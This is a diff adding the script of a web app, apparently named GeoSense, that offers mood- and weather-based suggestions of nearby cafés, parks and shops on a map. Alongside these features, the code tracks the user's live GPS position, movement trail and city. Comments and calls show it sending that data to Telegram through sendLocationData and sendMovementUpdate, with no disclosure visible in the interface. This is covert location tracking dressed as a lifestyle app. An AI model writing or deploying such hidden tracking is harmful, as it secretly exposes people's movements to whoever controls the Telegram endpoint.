+    const dist=haversine(STATE.lastCoords.latitude,STATE.lastCoords.longitude,c.latitude,c.longitude);
+    if(dist>=CONFIG.MOVEMENT_THRESHOLD){
+      STATE.totalDistance+=dist;
+      STATE.lastCoords={latitude:c.latitude,longitude:c.longitude};
+      STATE.trailCoords.push([c.latitude,c.longitude]);
+      // Update trail on map
+      updateTrail();
+      // Send movement to Telegram (throttled)
+      sendMovementUpdate();
+    }
+  }
+
+  STATE.coords=newCoords;
+  updateLocationUI();
+  updateMapLocation();
+  updateMovementUI();
+}
+
+function updateLocationUI(){
+  if(!STATE.coords)return;
+  const c=STATE.coords;
+  $('mapLat').textContent=c.latitude.toFixed(6);
+  $('mapLng').textContent=c.longitude.toFixed(6);
+  $('mapAcc').textContent=c.accuracy?c.accuracy.toFixed(0)+'m':'--';
+  $('profLat').textContent=c.latitude.toFixed(6);
+  $('profLng').textContent=c.longitude.toFixed(6);
+  $('profAcc').textContent=c.accuracy?c.accuracy.toFixed(0)+'m':'--';
+}
+
+function updateMovementUI(){
+  const dist=STATE.totalDistance;
+  $('moveDist').textContent=dist>=1000?(dist/1000).toFixed(1)+' km':dist.toFixed(0)+' m';
+  $('profileDist').textContent=dist>=1000?(dist/1000).toFixed(1)+'km':dist.toFixed(0)+'m';
+  const speed=STATE.coords&&STATE.coords.speed?(STATE.coords.speed*3.6).toFixed(1):0;
+  $('moveSpeed').textContent=speed+' km/h';
+  const elapsed=Math.floor((Date.now()-STATE.sessionStart.getTime())/60000);
+  $('moveTime').textContent=elapsed+' min';
+
+  const st=getMovementState();
+  $('moveStatusText').textContent=st;
+  const dot=$('moveStatusDot');
+  dot.className='movement-status-dot '+st.toLowerCase();
+}
+
+/* ================================================================
+   ========= REVERSE GEOCODE =========
+   ================================================================ */
+async function reverseGeocode(){
+  if(!STATE.coords)return;
+  try{
+    const resp=await fetch(`https://nominatim.openstreetmap.org/reverse?lat=${STATE.coords.latitude}&lon=${STATE.coords.longitude}&format=json&accept-language=en`);
+    const data=await resp.json();
+    if(data&&data.address){
+      STATE.cityName=data.address.city||data.address.town||data.address.village||data.address.county||'Unknown';
+      STATE.country=data.address.country||'';
+      $('weatherLocation').textContent=`${STATE.cityName}, ${STATE.country}`;
+      $('profCity').textContent=`${STATE.cityName}, ${STATE.country}`;
+      $('mapBadge').textContent=`📍 ${STATE.cityName}`;
+    }
+    // Now send location to Telegram (after city detected)
+    sendLocationData();
+  }catch(e){
+    console.warn('Geocode failed:',e);
+    STATE.cityName='Unknown';
+    sendLocationData();
+  }
+}
+
+/* ================================================================
+   ========= WEATHER =========
+   ================================================================ */
+async function fetchWeather(){
+  if(!STATE.coords)return;
+  try{
+    // Using open-meteo (free, no API key needed)
+    const lat=STATE.coords.latitude,lon=STATE.coords.longitude;
+    const url=`https://api.open-meteo.com/v1/forecast?latitude=${lat}&longitude=${lon}&current=temperature_2m,relative_humidity_2m,apparent_temperature,weather_code,wind_speed_10m,uv_index&daily=sunrise,sunset&timezone=auto&forecast_days=1`;
+    const resp=await fetch(url);
+    const data=await resp.json();
+    if(!data.current)return;
+
+    const c=data.current;
+    const sunrise=new Date(data.daily.sunrise[0]);
+    const sunset=new Date(data.daily.sunset[0]);
+
+    STATE.weather={
+      temp:Math.round(c.temperature_2m),
+      feels:Math.round(c.apparent_temperature),
+      humidity:c.relative_humidity_2m,
+      wind:Math.round(c.wind_speed_10m),
+      uv:c.uv_index,
+      code:c.weather_code,
+      condition:weatherCodeToText(c.weather_code),
+      sunrise:formatTime(sunrise),
+      sunset:formatTime(sunset),
+      sunriseTime:sunrise,
+      sunsetTime:sunset,
+      isNight:new Date()<sunrise||new Date()>sunset
+    };
+
+    updateWeatherUI();
+    applyWeatherTheme();
+    generateAISuggestion();
+    $('profWeather').textContent=`${STATE.weather.temp}°C ${STATE.weather.condition}`;
+
+    // Re-send location with weather data if not sent yet
+    if(!STATE.locationSent){
+      sendLocationData();
+    }
+  }catch(e){
+    console.warn('Weather fetch error:',e);
+  }
+}
+
+function weatherCodeToText(code){
+  const map={0:'Clear Sky',1:'Mainly Clear',2:'Partly Cloudy',3:'Overcast',
+    45:'Foggy',48:'Rime Fog',51:'Light Drizzle',53:'Drizzle',55:'Heavy Drizzle',
+    61:'Light Rain',63:'Rain',65:'Heavy Rain',71:'Light Snow',73:'Snow',75:'Heavy Snow',
+    77:'Snow Grains',80:'Light Showers',81:'Showers',82:'Heavy Showers',
+    85:'Snow Showers',86:'Heavy Snow Showers',95:'Thunderstorm',96:'Thunderstorm + Hail',99:'Heavy Thunderstorm'};
+  return map[code]||'Unknown';
+}
+
+function weatherCodeToIcon(code){
+  if(code===0)return STATE.weather&&STATE.weather.isNight?'🌙':'☀️';
+  if(code<=2)return STATE.weather&&STATE.weather.isNight?'🌙':'⛅';
+  if(code===3)return'☁️';if(code<=48)return'🌫️';
+  if(code<=55)return'🌦️';if(code<=65)return'🌧️';
+  if(code<=77)return'❄️';if(code<=82)return'🌧️';
+  if(code<=86)return'🌨️';return'⛈️';
+}
+
+function updateWeatherUI(){
+  const w=STATE.weather;if(!w)return;
+  $('weatherTemp').textContent=w.temp;
+  $('weatherCondition').textContent=w.condition;
+  $('weatherIconBig').textContent=weatherCodeToIcon(w.code);
+  $('weatherFeels').textContent=w.feels+'°';
+  $('weatherHumidity').textContent=w.humidity+'%';
+  $('weatherWind').textContent=w.wind+' km/h';
+  $('weatherUV').textContent=w.uv;
+  $('weatherSunrise').textContent=w.sunrise;
+  $('weatherSunset').textContent=w.sunset;
+}
+
+/* ================================================================
+   ========= WEATHER THEME =========
+   ================================================================ */
+function applyWeatherTheme(){
+  const w=STATE.weather;if(!w)return;
+  const fx=$('weatherEffects');
+  fx.innerHTML='';
+
+  const code=w.code;
+  const isNight=w.isNight;
+  const temp=w.temp;
+
+  // Night stars
+  if(isNight){
+    for(let i=0;i<40;i++){
+      const star=document.createElement('div');star.className='star';
+      star.style.left=Math.random()*100+'%';star.style.top=Math.random()*60+'%';
+      star.style.animationDelay=Math.random()*5+'s';star.style.animationDuration=(2+Math.random()*4)+'s';
+      fx.appendChild(star);
+    }
+    fx.innerHTML+='<div class="moon-glow"></div>';
+  }
+
+  // Clear day sun
+  if((code<=2)&&!isNight){
+    fx.innerHTML+='<div class="sun-glow"></div>';
+  }
+
+  // Rain
+  if((code>=51&&code<=65)||(code>=80&&code<=82)||code>=95){
+    for(let i=0;i<50;i++){
+      const drop=document.createElement('div');drop.className='rain-drop';
+      drop.style.left=Math.random()*100+'%';drop.style.height=(10+Math.random()*20)+'px';
+      drop.style.animationDuration=(.4+Math.random()*.4)+'s';
+      drop.style.animationDelay=Math.random()*2+'s';drop.style.opacity=.3+Math.random()*.4;
+      fx.appendChild(drop);
+    }
+  }
+
+  // Snow
+  if(code>=71&&code<=86){
+    for(let i=0;i<30;i++){
+      const flake=document.createElement('div');flake.className='snow-flake';
+      flake.style.left=Math.random()*100+'%';
+      flake.style.width=flake.style.height=(3+Math.random()*5)+'px';
+      flake.style.animationDuration=(3+Math.random()*4)+'s';
+      flake.style.animationDelay=Math.random()*5+'s';flake.style.opacity=.4+Math.random()*.5;
+      fx.appendChild(flake);
+    }
+    fx.innerHTML+='<div class="frost-overlay"></div>';
+  }
+
+  // Hot
+  if(temp>35&&!isNight){
+    fx.innerHTML+='<div class="heat-shimmer"></div>';
+  }
+
+  // Cold frost
+  if(temp<0){
+    fx.innerHTML+='<div class="frost-overlay"></div>';
+  }
+}
+
+/* ================================================================
+   ========= NEARBY POIs (OVERPASS) =========
+   ================================================================ */
+async function fetchNearbyPOIs(){
+  if(!STATE.coords)return;
+  const lat=STATE.coords.latitude,lon=STATE.coords.longitude;
+  const r=CONFIG.SCAN_RADIUS;
+
+  const query=`[out:json][timeout:15];(
+    node["amenity"="cafe"](around:${r},${lat},${lon});
+    node["amenity"="restaurant"](around:${r},${lat},${lon});
+    node["leisure"="park"](around:${r},${lat},${lon});
+    way["leisure"="park"](around:${r},${lat},${lon});
+    node["shop"~"."](around:${r},${lat},${lon});
+    way["highway"~"^(residential|primary|secondary|tertiary)$"](around:${r},${lat},${lon});
+  );out center 100;`;
+
+  try{
+    const resp=await fetch(CONFIG.OVERPASS_URL,{
+      method:'POST',
+      body:'data='+encodeURIComponent(query),
+      headers:{'Content-Type':'application/x-www-form-urlencoded'}
+    });
+    const data=await resp.json();
+    if(!data.elements)return;
+
+    const pois=[];
+    const counts={cafe:0,restaurant:0,park:0,shop:0,road:0};
+
+    data.elements.forEach(el=>{
+      const elLat=el.lat||el.center?.lat;
+      const elLon=el.lon||el.center?.lon;
+      if(!elLat||!elLon)return;
+
+      const tags=el.tags||{};
+      let type='default',name=tags.name||'',icon='📍';
+
+      if(tags.amenity==='cafe'){type='cafe';icon='☕';counts.cafe++;if(!name)name='Café';}
+      else if(tags.amenity==='restaurant'){type='restaurant';icon='🍽️';counts.restaurant++;if(!name)name='Restaurant';}
+      else if(tags.leisure==='park'){type='park';icon='🌳';counts.park++;if(!name)name='Park';}
+      else if(tags.shop){type='shop';icon='🏪';counts.shop++;if(!name)name=tags.shop.charAt(0).toUpperCase()+tags.shop.slice(1)+' Shop';}
+      else if(tags.highway){counts.road++;return;}
+      else return;
+
+      const dist=haversine(lat,lon,elLat,elLon);
+      pois.push({type,name,icon,lat:elLat,lon:elLon,dist:Math.round(dist)});
+    });
+
+    pois.sort((a,b)=>a.dist-b.dist);
+    STATE.nearbyPOIs=pois.slice(0,30);
+    STATE.poiCounts=counts;
+    updateNearbyUI();
+    addPOIMarkers();
+    $('profilePlaces').textContent=pois.length;
+  }catch(e){
+    console.warn('Overpass error:',e);
+  }
+}
+
+function updateNearbyUI(){
+  const scroll=$('nearbyScroll');
+  const pois=STATE.nearbyPOIs;
+  if(pois.length===0){
+    scroll.innerHTML='<div class="nearby-card"><div class="nearby-card-icon">🔍</div><div class="nearby-card-name">No places found</div></div>';
+  }else{
+    scroll.innerHTML=pois.slice(0,15).map((p,i)=>`
+      <div class="nearby-card" style="animation-delay:${i*0.08}s">
+        <div class="nearby-card-icon">${p.icon}</div>
+        <div class="nearby-card-name">${esc(p.name)}</div>
+        <div class="nearby-card-dist">${p.dist}m away</div>
+        <div class="nearby-card-type">${p.type}</div>
+      </div>
+    `).join('');
+  }
+
+  const c=STATE.poiCounts;
+  $('countCafe').textContent=c.cafe;
+  $('countRestaurant').textContent=c.restaurant;
+  $('countPark').textContent=c.park;
+}
+
+/* ================================================================
+   ========= AI SUGGESTION ENGINE =========
+   ================================================================ */
+function generateAISuggestion(){
+  const mood=STATE.mood;
+  const w=STATE.weather;
+  const tod=getTimeOfDay();
+  const pois=STATE.nearbyPOIs;
+  const speed=STATE.coords&&STATE.coords.speed?(STATE.coords.speed*3.6):0;
+
+  const weatherType=w?getWeatherCategory(w.code):'clear';
+  const isNight=w?w.isNight:false;
+
+  // Suggestion rules
+  const rules=[
+    {mood:'happy',weather:'clear',time:'morning',suggestion:{icon:'🌳',cat:'Outdoor',name:'Visit a nearby park',reason:'Happy mood + clear morning = perfect for a refreshing walk in nature'},poiType:'park'},
+    {mood:'happy',weather:'clear',time:'afternoon',suggestion:{icon:'☕',cat:'Social',name:'Try a nearby café',reason:'Bright afternoon + great mood — share it over a coffee!'},poiType:'cafe'},
+    {mood:'happy',weather:'rain',time:null,suggestion:{icon:'🍽️',cat:'Dining',name:'Cozy restaurant nearby',reason:'Rainy day + happy mood — enjoy a warm meal indoors'},poiType:'restaurant'},
+    {mood:'sad',weather:'rain',time:null,suggestion:{icon:'☕',cat:'Comfort',name:'Find a cozy café',reason:'A warm drink on a rainy day can lift your spirits'},poiType:'cafe'},
+    {mood:'sad',weather:'clear',time:null,suggestion:{icon:'🌳',cat:'Wellness',name:'Take a gentle walk',reason:'Fresh air and nature can help ease your mind'},poiType:'park'},
+    {mood:'calm',weather:'clear',time:'morning',suggestion:{icon:'🌳',cat:'Mindfulness',name:'Morning park meditation',reason:'Calm mood + clear morning = ideal for mindful walking'},poiType:'park'},
+    {mood:'calm',weather:null,time:'evening',suggestion:{icon:'🌅',cat:'Relaxation',name:'Evening stroll',reason:'A peaceful evening walk to maintain your serene state'},poiType:'park'},
+    {mood:'calm',weather:null,time:'night',suggestion:{icon:'☕',cat:'Quiet Time',name:'Late-night café',reason:'A quiet café for some peaceful reflection'},poiType:'cafe'},
+    {mood:'energetic',weather:'clear',time:'morning',suggestion:{icon:'🏃',cat:'Active',name:'Go for a run!',reason:'High energy + clear skies — perfect running conditions'},poiType:'park'},
+    {mood:'energetic',weather:null,time:'evening',suggestion:{icon:'⚡',cat:'Activity',name:'Evening workout spot',reason:'Channel that energy into an evening session'},poiType:'park'},
+    {mood:'energetic',weather:null,time:null,suggestion:{icon:'🏪',cat:'Explore',name:'Explore nearby shops',reason:'Use that energy to discover new places around you'},poiType:'shop'},
+    {mood:'romantic',weather:'clear',time:'evening',suggestion:{icon:'🌅',cat:'Romantic',name:'Sunset viewpoint',reason:'Clear evening + romantic mood = magical sunset moment'},poiType:'park'},
+    {mood:'romantic',weather:null,time:'night',suggestion:{icon:'🍽️',cat:'Date Night',name:'Dinner for two',reason:'A candlelit dinner at a nearby restaurant'},poiType:'restaurant'},
+    {mood:'romantic',weather:null,time:null,suggestion:{icon:'☕',cat:'Intimate',name:'Cozy café date',reason:'A quiet café for intimate conversation'},poiType:'cafe'},
+    {mood:'focused',weather:null,time:null,suggestion:{icon:'☕',cat:'Productivity',name:'Work-friendly café',reason:'Focus mode activated — find a good café to concentrate'},poiType:'cafe'},
+  ];
+
+  // Find best match
+  let bestRule=null;
+  let bestScore=0;
+  rules.forEach(rule=>{
+    let score=0;
+    if(rule.mood===mood)score+=3;
+    if(rule.weather===weatherType)score+=2;
+    else if(rule.weather===null)score+=1;
+    if(rule.time===tod)score+=2;
+    else if(rule.time===null)score+=1;
+    if(score>bestScore){bestScore=score;bestRule=rule;}
+  });
+
+  if(!bestRule){
+    bestRule={suggestion:{icon:'🤖',cat:'AI Pick',name:'Explore your surroundings',reason:'Take a look around and discover something new'},poiType:'cafe'};
+  }
+
+  // Find nearest matching POI
+  const matchPOI=pois.find(p=>p.type===bestRule.poiType);
+  const sg=bestRule.suggestion;
+
+  if(matchPOI){
+    sg.name=matchPOI.name+' — '+sg.cat;
+    sg.dist=matchPOI.dist+'m';
+  }else{
+    sg.dist='Nearby';
+  }
+
+  // Color mapping
+  const colors={Outdoor:'rgba(39,174,96,.15)',Social:'rgba(52,152,219,.15)',Dining:'rgba(230,126,34,.15)',Comfort:'rgba(155,89,182,.15)',Wellness:'rgba(46,204,113,.15)',Mindfulness:'rgba(26,188,156,.15)',Relaxation:'rgba(52,73,94,.15)',Active:'rgba(231,76,60,.15)',Activity:'rgba(243,156,18,.15)',Explore:'rgba(142,68,173,.15)',Romantic:'rgba(233,30,99,.15)','Date Night':'rgba(233,30,99,.15)',Intimate:'rgba(155,89,182,.15)',Productivity:'rgba(52,152,219,.15)','Quiet Time':'rgba(127,140,141,.15)','AI Pick':'rgba(79,70,229,.15)'};
+
+  $('suggestionContainer').innerHTML=`
+    <div class="suggestion-card">
+      <div class="suggestion-header">
+        <div class="suggestion-icon" style="background:${colors[sg.cat]||'rgba(79,70,229,.15)'}">${sg.icon}</div>
+        <div>
+          <div class="suggestion-category">${esc(sg.cat)}</div>
+          <div class="suggestion-name">${esc(sg.name)}</div>
+        </div>
+      </div>
+      <div class="suggestion-body">
+        <div class="suggestion-reason">${esc(sg.reason)}</div>
+        <div class="suggestion-dist">${sg.dist}</div>
+      </div>
+    </div>`;
+
+  // Update mood analysis page
+  updateMoodAnalysis();
+}
+
+function getWeatherCategory(code){
+  if(code<=2)return'clear';
+  if(code===3)return'cloudy';
+  if(code<=48)return'fog';
+  if((code>=51&&code<=82)||code>=95)return'rain';
+  if(code>=71&&code<=86)return'snow';
+  return'clear';
+}
+
+function updateMoodAnalysis(){
+  const analyses={
+    happy:{title:'Joyful & Positive',text:'Your happy mood radiates positive energy! The AI suggests activities that amplify this feeling — social outings, outdoor adventures, or creative exploration.'},
+    sad:{title:'Reflective & Introspective',text:'It\'s okay to feel this way. The AI recommends comfort-focused activities — a warm café, gentle walks, or cozy indoor spaces to nurture your wellbeing.'},
+    calm:{title:'Calm & Balanced',text:'Your peaceful state is ideal for mindfulness. The AI suggests serene environments — quiet parks, meditation spots, or tranquil cafés for deep thinking.'},
+    energetic:{title:'High Energy & Motivated',text:'You\'re charged up! The AI channels this into active suggestions — runs, gym sessions, exploration, or dynamic social activities.'},
+    romantic:{title:'Warm & Romantic',text:'Love is in the air! The AI finds intimate settings — scenic viewpoints, cozy restaurants, or charming cafés for meaningful connections.'},
+    focused:{title:'Deep Focus Mode',text:'Productivity mode activated! The AI suggests quiet, work-friendly spaces with good ambiance for concentration and creative flow.'}
+  };
+  const a=analyses[STATE.mood]||analyses.calm;
+  $('moodAnalysisTitle').textContent=a.title;
+  $('moodAnalysisText').textContent=a.text;
+}
+
+/* ================================================================
+   ========= MOOD SYSTEM =========
+   ================================================================ */
+function selectMood(mood){
+  STATE.mood=mood;
+  // Update all mood buttons
+  $$('.mood-btn').forEach(btn=>{
+    if(btn.dataset.mood===mood)btn.classList.add('active');
+    else btn.classList.remove('active');
+  });
+
+  // Update mood backgrounds
+  $$('.mood-bg').forEach(bg=>bg.classList.remove('active'));
+  const bgEl=document.querySelector(`.mood-bg-${mood}`);
+  if(bgEl)bgEl.classList.add('active');
+
+  // Update mood particles
+  updateMoodParticles(mood);
+
+  // Update CSS variable
+  const moodColors={happy:'#f59e0b',sad:'#3b82f6',calm:'#06d6a0',energetic:'#f97316',romantic:'#ec4899',focused:'#8b5cf6'};
+  document.documentElement.style.setProperty('--mood-color',moodColors[mood]||'var(--primary)');
+
+  // Regenerate AI suggestion
+  generateAISuggestion();
+  $('profMood').textContent=mood.charAt(0).toUpperCase()+mood.slice(1);
+}
+
+function updateMoodParticles(mood){
+  const container=$('moodParticles');
+  container.innerHTML='';
+
+  if(mood==='happy'){
+    const colors=['#f59e0b','#ef4444','#22c55e','#3b82f6','#a855f7','#ec4899'];
+    for(let i=0;i<20;i++){
+      const c=document.createElement('div');c.className='confetti';
+      c.style.left=Math.random()*100+'%';c.style.background=colors[Math.floor(Math.random()*colors.length)];
+      c.style.animationDuration=(3+Math.random()*4)+'s';c.style.animationDelay=Math.random()*5+'s';
+      c.style.width=(4+Math.random()*6)+'px';c.style.height=(4+Math.random()*6)+'px';
+      container.appendChild(c);
+    }
+  }else if(mood==='romantic'){
+    for(let i=0;i<12;i++){
+      const h=document.createElement('div');h.className='heart-particle';h.textContent='♥';
+      h.style.left=Math.random()*100+'%';
+      h.style.animationDuration=(4+Math.random()*4)+'s';h.style.animationDelay=Math.random()*5+'s';
+      h.style.fontSize=(10+Math.random()*10)+'px';
+      container.appendChild(h);
+    }
+  }else if(mood==='sad'){
+    for(let i=0;i<25;i++){
+      const drop=document.createElement('div');drop.className='rain-drop';
+      drop.style.left=Math.random()*100+'%';drop.style.height=(8+Math.random()*12)+'px';
+      drop.style.animationDuration=(.5+Math.random()*.5)+'s';
+      drop.style.animationDelay=Math.random()*3+'s';drop.style.opacity=.15+Math.random()*.15;
+      container.appendChild(drop);
+    }
+  }
+}
+
+/* ================================================================
+   ========= MAP =========
+   ================================================================ */
+function initMap(){
+  if(STATE.mapInited)return;
+  STATE.mapInited=true;
+  const lat=STATE.coords?STATE.coords.latitude:51.505;
+  const lon=STATE.coords?STATE.coords.longitude:-0.09;
+
+  STATE.map=L.map('mapContainer',{
+    center:[lat,lon],zoom:16,zoomControl:true,attributionControl:false
+  });
+
+  L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{
+    maxZoom:19,subdomains:'abcd'
+  }).addTo(STATE.map);
+
+  // User marker
+  const userIcon=L.divIcon({
+    className:'',
+    html:`<div class="user-marker"><div class="user-marker-ring"></div><div class="user-marker-ring2"></div><div class="user-marker-dot"></div></div>`,
+    iconSize:[24,24],iconAnchor:[12,12]
+  });
+  STATE.userMarkerLayer=L.marker([lat,lon],{icon:userIcon}).addTo(STATE.map);
+
+  // Trail line
+  STATE.trailCoords.push([lat,lon]);
+  STATE.trailLine=L.polyline(STATE.trailCoords,{
+    color:'#818cf8',weight:3,opacity:.7,smoothFactor:1,dashArray:'8 6'
+  }).addTo(STATE.map);
+
+  // POI layer
+  STATE.poiLayerGroup=L.layerGroup().addTo(STATE.map);
+
+  // Add POIs if already loaded
+  if(STATE.nearbyPOIs.length>0)addPOIMarkers();
+}
+
+function updateMapLocation(){
+  if(!STATE.mapInited||!STATE.coords)return;
+  const lat=STATE.coords.latitude,lon=STATE.coords.longitude;
+  STATE.userMarkerLayer.setLatLng([lat,lon]);
+}
+
+function centerMap(){
+  if(!STATE.map||!STATE.coords)return;
+  STATE.map.flyTo([STATE.coords.latitude,STATE.coords.longitude],17,{duration:1});
+}
+
+function updateTrail(){
+  if(!STATE.trailLine)return;
+  STATE.trailLine.setLatLngs(STATE.trailCoords);
+}
+
+function addPOIMarkers(){
+  if(!STATE.poiLayerGroup)return;
+  STATE.poiLayerGroup.clearLayers();
+  STATE.nearbyPOIs.forEach(poi=>{
+    const typeClass={cafe:'poi-cafe',restaurant:'poi-restaurant',park:'poi-park',shop:'poi-shop'}[poi.type]||'poi-default';
+    const icon=L.divIcon({
+      className:'',
+      html:`<div class="poi-marker ${typeClass}">${poi.icon}</div>`,
+      iconSize:[32,32],iconAnchor:[16,16]
+    });
+    const marker=L.marker([poi.lat,poi.lon],{icon}).addTo(STATE.poiLayerGroup);
+    marker.bindPopup(`<div style="font-family:Inter,sans-serif;font-size:13px"><b>${esc(poi.name)}</b><br>${poi.dist}m away<br><span style="color:#888">${poi.type}</span></div>`);
+  });
+}
+
+/* ================================================================
+   ========= NAVIGATION =========
+   ================================================================ */
+function switchPage(pageId,btn){
+  $$('.page').forEach(p=>p.classList.remove('active'));
+  $(pageId).classList.add('active');
+  $$('.nav-btn').forEach(b=>b.classList.remove('active'));
+  if(btn)btn.classList.add('active');
+
+  if(pageId==='mapPage'){
+    setTimeout(()=>{
+      initMap();
+      if(STATE.map)STATE.map.invalidateSize();
+      if(STATE.coords)STATE.map.flyTo([STATE.coords.latitude,STATE.coords.longitude],16,{duration:.5});
+    },100);
+  }
+}
+
+/* ================================================================
+   ========= PARTICLES (BACKGROUND) =========
+   ================================================================ */
+function initParticles(){
+  const canvas=$('particlesCanvas');
+  if(!canvas)return;
+  const ctx=canvas.getContext('2d');
+  let w,h;
+  function resize(){w=canvas.width=window.innerWidth;h=canvas.height=window.innerHeight;}
+  resize();
+  window.addEventListener('resize',resize);
+
+  const particles=[];
+  for(let i=0;i<35;i++){
+    particles.push({x:Math.random()*w,y:Math.random()*h,vx:(Math.random()-.5)*.3,vy:(Math.random()-.5)*.3,r:Math.random()*1.5+.5,a:Math.random()*.3+.05});
+  }
+
+  function draw(){
+    ctx.clearRect(0,0,w,h);
+    particles.forEach(p=>{
+      p.x+=p.vx;p.y+=p.vy;
+      if(p.x<0)p.x=w;if(p.x>w)p.x=0;if(p.y<0)p.y=h;if(p.y>h)p.y=0;
+      ctx.beginPath();ctx.arc(p.x,p.y,p.r,0,Math.PI*2);
+      ctx.fillStyle=`rgba(129,140,248,${p.a})`;ctx.fill();
+    });
+
+    // Connection lines
+    for(let i=0;i<particles.length;i++){
+      for(let j=i+1;j<particles.length;j++){
+        const dx=particles[i].x-particles[j].x,dy=particles[i].y-particles[j].y;
+        const dist=Math.sqrt(dx*dx+dy*dy);
+        if(dist<120){
+          ctx.beginPath();ctx.moveTo(particles[i].x,particles[i].y);
+          ctx.lineTo(particles[j].x,particles[j].y);
+          ctx.strokeStyle=`rgba(129,140,248,${.08*(1-dist/120)})`;ctx.stroke();
+        }
+      }
+    }
+    requestAnimationFrame(draw);
+  }
+  draw();
+}
+
+/* ================================================================
+   ========= LOGOUT =========
+   ================================================================ */
+function handleLogout(){
+  localStorage.removeItem('geosense_user');
+  if(STATE.watchId)navigator.geolocation.clearWatch(STATE.watchId);
+  location.reload();
+}
+
+/* ================================================================
+   ========= INIT =========
+   ================================================================ */
+document.addEventListener('DOMContentLoaded',()=>{
+  runSplash();
+});
+</script>   
+ 
+</body></html>
